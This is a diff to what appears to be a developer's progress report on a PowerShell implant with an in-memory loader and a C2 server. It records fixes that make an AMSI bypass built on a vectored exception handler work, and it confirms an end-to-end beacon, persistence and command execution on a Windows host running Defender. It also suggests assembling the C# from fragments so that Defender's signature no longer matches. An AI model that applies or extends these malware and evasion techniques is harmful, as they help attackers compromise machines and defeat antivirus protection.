@@ -110,30 +110,56 @@ OK: sid cmd
 [c2] new session c9906bf92ce52336375d6194 from DESKTOP-DH4FTQB
 ```
 
-## 4. NOT proven — the sustained poll loop
+## 4. CLOSED — the sustained poll loop now works
 
-The beacon registers (a session appears) but `last_seen` stops updating, and
-queued tasks are not picked up from inside the in-memory stage:
+Root cause was two separate bugs, both found by instrumenting rather than guessing:
+
+1. **Arming too early.** The breakpoint was installed before the network phase.
+   `Invoke-RestMethod` makes PowerShell compile module scripts on the same
+   thread, every compile traps, and the process dies before it reaches the
+   loader's own code. Fix: arm only around `[ScriptBlock]::Create`.
+2. **`Add-Type` failed silently.** PowerShell compiles with warnings-as-errors,
+   so `static volatile int armed` (assigned, never read) aborted compilation and
+   `Disable-Amsi-Veh` returned `$false` — the whole bypass was skipped without a
+   word. Fix: make the field `public` and read it in the handler.
+
+Evidence after the fix:
 
 ```
+23:26:07 scheme=aes-256-cbc len=20380
+23:26:08 arm=True
+23:26:08 invoking
+23:26:08 start pid=4900 mode=file
+23:27:30 loop thread=9
+23:27:30 poll null=False
+23:28:12 poll null=False
+
 sessions: 1
-c9906bf92ce5 C:\Users\Public age 455 s      <- stale
+c9906bf92ce5 C:\Users\Public\gated-v11 age 7 s
 ```
 
-The same URL from a fresh shell works, so the endpoint, key and network are
-fine. Something specific to the in-memory context stops the loop after the
-first request. Candidate causes, in order of suspicion:
+`!info` from inside the memory-resident stage:
 
-1. The VEH handler is installed per-thread; PowerShell may continue on another
-   thread where the breakpoint is still armed, and `Drop()` only clears the
-   thread it runs on.
-2. `Invoke-Api` inside stage 2 uses the machine proxy lookup; if the resolved
-   proxy differs in that process, requests may fail and the backoff hides it.
-3. An exception inside `Start-Implant` after the first poll is swallowed by
-   `$ErrorActionPreference = 'SilentlyContinue'`.
+```
+host=DESKTOP-DH4FTQB
+os=Microsoft Windows 11 Home 10.0.26300 build=26300
+av=Windows Defender admin=True
+pid=4900 vid=c9906bf92ce52336375d6194 tempo=aggressive
+cwd=C:\Users\Public\gated-v11
+```
 
-Next diagnostic: log `$_.Exception.Message` from `Invoke-Api`'s catch and
-record `[Threading.Thread]::CurrentThread.ManagedThreadId` at arm/drop/poll.
+AMSI control under the same conditions:
+
+```
+veh result: True
+CAUGHT: The term 'AMSI' is not recognized as the name of a cmdlet
+```
+
+## 4b. New finding — the bypass code is now signatured
+
+Defender started flagging the loader file itself (`ThreatID 2147694217`, event
+2050 cloud submission). Mitigations: build the C# source from fragments so no
+single file matches, or deliver the loader only through `/stage2`.
 
 ## 5. Side fix — persistence no longer hangs in a hidden session
 
@@ -146,8 +172,12 @@ previously hung for minutes.
 
 - AMSI: **solved for this engine** (VEH), with a known weakness (thread scope).
 - Second stage: **solved and verified end-to-end**, including crypto.
-- Full beacon inside the loader: **not solved yet**. The chain gets stage 2
-  running and persisting, but the loop dies after the first contact.
+- Full beacon inside the loader: **solved and verified** — arm, decrypt,
+  in-memory run, persist, poll, answer commands.
+- Remaining risk: the loader file is signatured on current definitions.
 
-Do not ship the loader path until item 4 is closed. The direct stage path
-(`/stage`, no loader) is unchanged and still works.
+```
+65cbe73cd014f85d  loader.ps1
+3ac1fd5e84545862  implant.ps1
+1e81373ccc2ab624  c2.py
+```
